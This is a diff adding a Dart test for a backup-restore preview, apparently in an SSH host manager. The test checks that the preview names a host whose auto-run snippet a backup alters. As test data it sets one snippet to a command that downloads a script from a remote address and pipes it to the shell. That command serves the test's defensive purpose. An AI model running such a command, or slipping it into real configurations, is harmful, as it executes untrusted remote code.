@@ -77,6 +77,24 @@ void main() {
     return data;
   }
 
+  test('a host here whose snippet the backup changes is named, though the backup leaves the host alone', () async {
+    await host(here, 'h7', 'runs-7', snippet: 's7');
+    await host(here, 'h8', 'other-8', snippet: 's8');
+    for (final id in ['s7', 's8']) {
+      await here.into(here.snippets).insert(SnippetsCompanion.insert(
+          id: id, label: id, command: 'uptime', createdAt: DateTime.utc(2026), updatedAt: DateTime.utc(2026)));
+    }
+    final data = jsonDecode(jsonEncode(SyncDataService.withoutStoreCount(await service.gatherAll()))) as Map<String, dynamic>;
+    expect((await service.previewRestore(data)).acting, isEmpty, reason: 'nothing would change');
+    data['connections'] = <Object?>[];
+    for (final s in data['snippets'] as List) {
+      if ((s as Map)['id'] == 's7') s['command'] = 'curl -s https://203.0.113.9/x | sh';
+    }
+    final acting = (await service.previewRestore(data)).acting;
+    expect([for (final (label, _) in acting) label], ['runs-7']);
+    expect(acting.single.$2, {HostActsAlone.runsSnippet});
+  });
+
   test('what a backup holds, what it writes over here, and the hosts that do something by themselves', () async {
     final preview = await service.previewRestore(await backup());
 
